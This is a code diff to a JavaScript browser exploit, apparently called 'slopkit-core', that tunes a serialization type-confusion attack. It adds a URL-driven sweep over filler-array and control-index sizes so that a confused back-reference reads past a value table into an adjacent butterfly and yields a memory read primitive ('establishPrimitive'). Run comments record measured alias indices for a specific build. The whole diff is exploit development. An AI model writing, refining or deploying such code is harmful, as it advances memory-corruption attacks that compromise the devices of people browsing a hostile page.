@@ -3,10 +3,17 @@ const AUTO_RETRY_DELAY_MS = 1500;
 
 const K = 2;
 const DUPLICATE_INDEX = 2;
-const CONTROL_INDEX = 0xffff;
+// run54: the control slot and the filler length are now configuration, not
+// constants. The alias target came back as filler[32764] on every confused
+// attempt, and 32764 is exactly (0x10000 - 8) / 2 -- the root array's length
+// leaking into the back-reference index. Whether that index is fixed or scales
+// with the graph decides everything: if it is fixed, a small enough graph puts
+// it past the end of the value table and the read becomes the predecessor
+// butterfly, which is the primitive the whole plan needs.
+let CONTROL_INDEX = 0xffff;
 const CONTROL_INT = -64000;
 const FILLER_BIGINTS = K - 1;
-const FILLER_OBJECTS = 0xfffe - K;
+let FILLER_LEN = 0xfffd;
 const EXPECTED_LENGTH = 0x50001;
 const CELL_BYTES = 0x30;
 const FUNCTION_BYTES = 0x20;
@@ -234,7 +241,7 @@ const IDENT_OFFSET = 0x20;
 const LEAK_SLOT_INDEX = 2;
 const LEAK_SLOT_OFFSET = 0x10 + 8 * LEAK_SLOT_INDEX;
 
-const REVISION = "slopkit-core-13";
+const REVISION = "slopkit-core-14";
 const attemptKey = `${REVISION}:attempts`;
 
 const burstKey = `${REVISION}:burst`;
@@ -920,10 +927,55 @@ function resetAttemptState() {
   holderHeader.fill(0);
 }
 
+// run54: one page load can sample several graph shapes instead of one shape
+// per reload, because every attempt already rebuilds the store. `?sweep=1`
+// walks a preset ladder that brackets the alias index; `?fl=`/`?ci=` pin a
+// single shape for a focused run.
+//
+// The ladder is built around the one number the last run measured: the
+// confused slot aliased filler[32764]. Shapes where 32764 is inside the value
+// table should alias a filler element; shapes where the table is smaller than
+// 32764 should read past its end.
+const SWEEP_LADDER = [
+  { fl: 0xfffd, ci: 0xffff }, // baseline: reproduces filler=32764
+  { fl: 0x7ff0, ci: 0xffff }, // filler ends just below the alias index
+  { fl: 0x400, ci: 0xffff },  // alias index lands in the root array
+  { fl: 0x100, ci: 0x400 },   // small everything
+  { fl: 0x40, ci: 0x40 },     // table far smaller than 32764
+  { fl: 0x8000, ci: 0x80 },   // filler above the index, tiny root
+];
+
+let sweepLadder = null;
+let sweepIndex = 0;
+
+function initSweep() {
+  let q = null;
+  try { q = new URLSearchParams(location.search); } catch (e) { return; }
+  const fl = parseInt(q.get("fl"), 0);
+  const ci = parseInt(q.get("ci"), 0);
+  if (fl > 0) FILLER_LEN = fl;
+  if (ci > 0) CONTROL_INDEX = ci;
+  if (q.get("sweep") === "1") sweepLadder = SWEEP_LADDER;
+}
+
+function applySweepConfig() {
+  if (sweepLadder === null) return;
+  const cfg = sweepLadder[sweepIndex % sweepLadder.length];
+  FILLER_LEN = cfg.fl;
+  CONTROL_INDEX = cfg.ci;
+  emit(
+    "SSV-CONFIG",
+    `step=${sweepIndex % sweepLadder.length}-fl=0x${cfg.fl.toString(16)}` +
+      `-ci=0x${cfg.ci.toString(16)}`,
+  );
+  sweepIndex++;
+}
+
 function startAttempt() {
   if (fakeReleased) return;
   if (stopped) return;
   resetAttemptState();
+  applySweepConfig();
   try {
     sessionStorage.setItem(attemptKey, String(attemptNumber));
     attemptPersisted =
@@ -1059,17 +1111,18 @@ function buildAndStoreGraph() {
 
   emit("SSV-BUILD", `k=${K}-n=${DRAIN_COUNT}` +
     `-profile=${HX_MEM ? HX_MEM.name : "none"}` +
-    `-drainSz=${hex(DRAIN_SIZE)}`);
-  fillerGraph = new Array(0xfffd);
+    `-drainSz=${hex(DRAIN_SIZE)}` +
+    `-fl=0x${FILLER_LEN.toString(16)}-ci=0x${CONTROL_INDEX.toString(16)}`);
+  fillerGraph = new Array(FILLER_LEN);
   let pos = 0;
   // run48: the BigInt is load-bearing on 14.04. Without it the clone comes
   // back clean (len=65536, duplicate still shared) and the SSV never fires;
   // with it the state returns len=327681 with the duplicate broken. The
   // reference file's "clone throws on BigInt" note is wrong for this build.
   const huge = 1n << 40n;
-  for (let b = 0; b < FILLER_BIGINTS; ++b)
+  for (let b = 0; b < FILLER_BIGINTS && pos < FILLER_LEN; ++b)
     fillerGraph[pos++] = huge + BigInt(b);
-  for (let o = 0; o < FILLER_OBJECTS; ++o) fillerGraph[pos++] = {};
+  while (pos < FILLER_LEN) fillerGraph[pos++] = {};
 
   outerGraph = new Array(CONTROL_INDEX + 1);
   outerGraph[0] = fillerGraph;
@@ -1092,8 +1145,8 @@ let serializeProbed = false;
 function probeSerializedLength(withBigInt) {
   let root = null;
   try {
-    const filler = new Array(0xfffd);
-    for (let i = 0; i < 0xfffd; ++i)
+    const filler = new Array(FILLER_LEN);
+    for (let i = 0; i < FILLER_LEN; ++i)
       filler[i] = withBigInt && i === 0 ? 1n << 40n : {};
     const fence = { marker: 0x51515151, kind: "probe" };
     root = new Array(CONTROL_INDEX + 1);
@@ -1227,7 +1280,8 @@ function describeState(state, candidate) {
 
   emit(
     "SSV-STATE",
-    `isarr=${isArray}-len=${len}-r0=${filler}` +
+    `fl=0x${FILLER_LEN.toString(16)}-ci=0x${CONTROL_INDEX.toString(16)}` +
+      `-isarr=${isArray}-len=${len}-r0=${filler}` +
       `-r0arr=${fillerIsArray}-r0len=${fillerLen}` +
       `-ctrl=${control}`,
   );
@@ -1256,7 +1310,7 @@ function describeState(state, candidate) {
   emit(
     "SSV-STATE-FIND",
     `root=${rootHit}-filler=${fillerHit}` +
-      `-r0_65533=${SHORT(state[0] && state[0][0xfffd])}` +
+      `-r0last=${SHORT(state[0] && state[0][FILLER_LEN - 1])}` +
       `-r1=${SHORT(state[1])}-r2=${SHORT(state[DUPLICATE_INDEX])}`,
   );
 
@@ -2122,6 +2176,7 @@ export function establishPrimitive(options) {
   running = true;
   stopped = false;
   attemptNumber = 1;
+  initSweep();
   try {
     sessionStorage.removeItem(attemptKey);
   } catch {}
